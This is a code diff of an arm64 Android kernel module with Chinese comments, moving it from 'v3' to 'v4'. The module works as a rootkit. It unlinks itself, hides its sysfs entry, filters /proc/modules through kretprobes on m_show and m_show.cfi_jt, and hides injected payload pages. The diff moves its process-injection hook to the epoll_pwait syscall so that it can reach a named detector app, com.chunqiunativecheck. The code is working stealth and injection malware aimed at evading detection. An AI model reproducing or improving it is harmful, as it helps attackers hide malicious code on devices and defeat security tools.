@@ -102,6 +102,7 @@ static bool ksym_armed;
 #define FSD_CMD_MODHITS  17 /* 读 /proc/modules 过滤命中数 */
 #define FSD_CMD_MODHOFF  18 /* 卸掉 /proc/modules 过滤 */
 #define FSD_CMD_HIDEPGS  19 /* 读已登记的隐藏页组数 / 被挤掉组数 */
+#define FSD_CMD_UNSTEALTH 20 /* 一键恢复：回链 + 重建 sysfs + 卸 modules 过滤 */
 
 /* ---- 隐藏层：只记录要隐藏掉的地址/特征，具体过滤在各 kprobe 回调里 ----
  *
@@ -300,6 +301,15 @@ static long fsd_ioctl(struct file *file, unsigned int cmd, unsigned long arg)
 		return 0;
 	case FSD_CMD_HIDEPGS:
 		return (int)((hide_cnt & 0xff) | ((hide_dropped & 0xff) << 8));
+	case FSD_CMD_UNSTEALTH:
+		/*
+		 * 一键恢复所有痕迹开关：摘链会让 rmmod 找不到模块，
+		 * 所以卸载前必须先走这条（fsdd 的 z 命令）。
+		 */
+		fsd_relink_self();
+		fsd_sysfs_hide(0);
+		fsd_mod_remove();
+		return unlinked;
 	case FSD_CMD_TRACKED:
 		/* arg = (pid << 8) | fd，返回 1/0，给用户态确认追踪状态 */
 		return fsd_track_is((int)(arg >> 8), (int)(arg & 0xff)) ? 1 : 0;
@@ -490,7 +500,7 @@ static int fsd_read_result(void)
 		pr_info("%s:   [%d] %016lx\n", TAG, i, fsd_result_slots[i]);
 
 	fsd_mark_hidden_page(fsd_exec_addr, FSD_PAYLOAD_LEN);
-	pr_info("%s: HIDE PAGE SET %lx (+%lu) pages=%d dropped=%lu\n",
+	pr_info("%s: HIDE PAGE SET %lx-%lx pages=%d dropped=%lu\n",
 		TAG, fsd_exec_addr,
 		(fsd_exec_addr + FSD_PAYLOAD_LEN + 0xfffUL) & ~0xfffUL,
 		hide_cnt, hide_dropped);
@@ -866,6 +876,7 @@ static int fsd_report_delivered(void)
  */
 static bool modhide_on;
 static unsigned long mod_entered;
+static unsigned long mod_entered_jt;
 static unsigned long mod_hidden;
 
 static int fsd_kr_mod_pre(struct kretprobe_instance *ri, struct pt_regs *regs)
@@ -881,6 +892,22 @@ static int fsd_kr_mod_pre(struct kretprobe_instance *ri, struct pt_regs *regs)
 
 	slot[0] = m;
 	slot[1] = *(unsigned long *)(m + SEQ_COUNT_OFF);   /* 本次写入起点 */
+	return 0;
+}
+
+static int fsd_kr_modj_pre(struct kretprobe_instance *ri, struct pt_regs *regs)
+{
+	unsigned long m = regs->regs[0];
+	unsigned long *slot = (unsigned long *)ri->data;
+
+	slot[0] = 0;
+	slot[1] = 0;
+	mod_entered_jt++;
+	if (!modhide_on || !m)
+		return 1;
+
+	slot[0] = m;
+	slot[1] = *(unsigned long *)(m + SEQ_COUNT_OFF);
 	return 0;
 }
 
@@ -923,14 +950,32 @@ static struct kretprobe kr_mod = {
 	.data_size = 16,
 };
 
+/*
+ * m_show 是**间接调用**的目标（seq_read_iter 里 m->op->show(m, p)），
+ * 与 show_map_vma 那种"被同文件直接调用"不同：CFI 内核对函数取址时会
+ * 落到 .cfi_jt 别名，所以本体可能零命中、必须挂 .cfi_jt。
+ * 两个都装、分开计数，一次上机就能读出哪个是真实调用目标。
+ */
+static struct kretprobe kr_modj = {
+	.kp = { .symbol_name = "m_show.cfi_jt" },
+	.entry_handler = NULL,
+	.handler = NULL,
+	.maxactive = 64,
+	.data_size = 16,
+};
+
+static bool modhide_jt_on;
+
 static unsigned long fsd_mod_hits(void)
 {
-	return mod_hidden;
+	return (mod_hidden & 0xffffUL) |
+	       ((mod_entered & 0x7fUL) << 16) |
+	       ((mod_entered_jt & 0x7fUL) << 23);
 }
 
 static int fsd_mod_install(void)
 {
-	int ret;
+	int ret, ret2;
 
 	if (modhide_on)
 		return 0;
@@ -939,27 +984,57 @@ static int fsd_mod_install(void)
 	kr_mod.handler = fsd_kr_mod_ret;
 	ret = register_kretprobe(&kr_mod);
 	if (ret) {
-		pr_err("%s: kretprobe m_show %d (give up)\n", TAG, ret);
+		pr_err("%s: kretprobe m_show %d\n", TAG, ret);
 		kr_mod.entry_handler = NULL;
 		kr_mod.handler = NULL;
-		return ret;
+	} else {
+		pr_info("%s: m_show probe ok (addr=%px)\n", TAG, (void *)kr_mod.kp.addr);
 	}
+
+	kr_modj.entry_handler = fsd_kr_modj_pre;
+	kr_modj.handler = fsd_kr_mod_ret;
+	ret2 = register_kretprobe(&kr_modj);
+	if (ret2) {
+		pr_err("%s: kretprobe m_show.cfi_jt %d\n", TAG, ret2);
+		kr_modj.entry_handler = NULL;
+		kr_modj.handler = NULL;
+	} else {
+		modhide_jt_on = true;
+		pr_info("%s: m_show.cfi_jt probe ok (addr=%px)\n", TAG,
+			(void *)kr_modj.kp.addr);
+	}
+
+	if (ret && ret2)
+		return ret;          /* 两条都失败：如实上报，不重试 */
+
 	modhide_on = true;
-	pr_info("%s: /proc/modules filter armed on m_show (addr=%px)\n",
-		TAG, (void *)kr_mod.kp.addr);
+	pr_info("%s: /proc/modules filter armed (body=%d jt=%d)\n",
+		TAG, !ret, !ret2);
 	return 0;
 }
 
 static void fsd_mod_remove(void)
 {
-	if (!modhide_on)
+	int i = 0;
+
+	if (!modhide_on && !modhide_jt_on)
 		return;
-	unregister_kretprobe(&kr_mod);
-	kr_mod.entry_handler = NULL;
-	kr_mod.handler = NULL;
-	modhide_on = false;
-	pr_info("%s: /proc/modules filter removed (entered=%lu hidden=%lu)\n",
-		TAG, mod_entered, mod_hidden);
+	if (modhide_on) {
+		unregister_kretprobe(&kr_mod);
+		kr_mod.entry_handler = NULL;
+		kr_mod.handler = NULL;
+		modhide_on = false;
+		i++;
+	}
+	if (modhide_jt_on) {
+		unregister_kretprobe(&kr_modj);
+		kr_modj.entry_handler = NULL;
+		kr_modj.handler = NULL;
+		modhide_jt_on = false;
+		i++;
+	}
+	pr_info("%s: /proc/modules filter removed (%d probes, entered=%lu/%lu hidden=%lu)\n",
+		TAG, i, mod_entered, mod_entered_jt, mod_hidden);
 }
 
 /*
@@ -1075,9 +1150,21 @@ static void fsd_collect_in_target(void)
 		pr_info("%s:   [%d] %016lx\n", TAG, i, res[i]);
 }
 
+/*
+ * 投递入点候选：必须是**目标进程自己会频繁调用**的 syscall。
+ * 早先绑死 __arm64_sys_ioctl，实测春秋检测器（com.chunqiunativecheck）
+ * 启动后 wchan 一直是 do_epoll_wait / futex，根本不发 ioctl → 永远注入不进去。
+ * epoll_pwait 是所有安卓 UI 线程的阻塞点，命中率最高；ioctl 留作回退。
+ */
+static const char * const fsd_entry_syms[] = {
+	"__arm64_sys_epoll_pwait",
+	"__arm64_sys_ioctl",
+};
+
 static int fsd_arm(int pid)
 {
-	int ret;
+	int ret = -EINVAL;
+	unsigned int i;
 
 	if (kp_armed) {
 		target_pid = pid;
@@ -1086,11 +1173,16 @@ static int fsd_arm(int pid)
 	}
 	target_pid = pid;
 	fired = 0;
-	kp.symbol_name = "__arm64_sys_ioctl";
 	kp.pre_handler = fsd_kp_pre;
-	ret = register_kprobe(&kp);
+	for (i = 0; i < ARRAY_SIZE(fsd_entry_syms); i++) {
+		kp.symbol_name = fsd_entry_syms[i];
+		ret = register_kprobe(&kp);
+		if (!ret)
+			break;
+		pr_err("%s: register_kprobe on %s -> %d\n", TAG,
+			fsd_entry_syms[i], ret);
+	}
 	if (ret) {
-		pr_err("%s: register_kprobe %d\n", TAG, ret);
 		target_pid = 0;
 		return ret;
 	}
@@ -1152,7 +1244,7 @@ static int __init fsd_init(void)
 {
 	int fd;
 
-	pr_info("%s: ---- v3 build (multi-page hide + modules/sysfs filters) ----\n", TAG);
+	pr_info("%s: ---- v4 build (multi-page hide + epoll entry + modules/sysfs filters) ----\n", TAG);
 	pr_info("%s: module name = %s\n", TAG, THIS_MODULE->name);
 	pr_info("%s: version = %d.%d.%d this_module=%px\n", TAG,
 		(LINUX_VERSION_CODE >> 16) & 0xff,
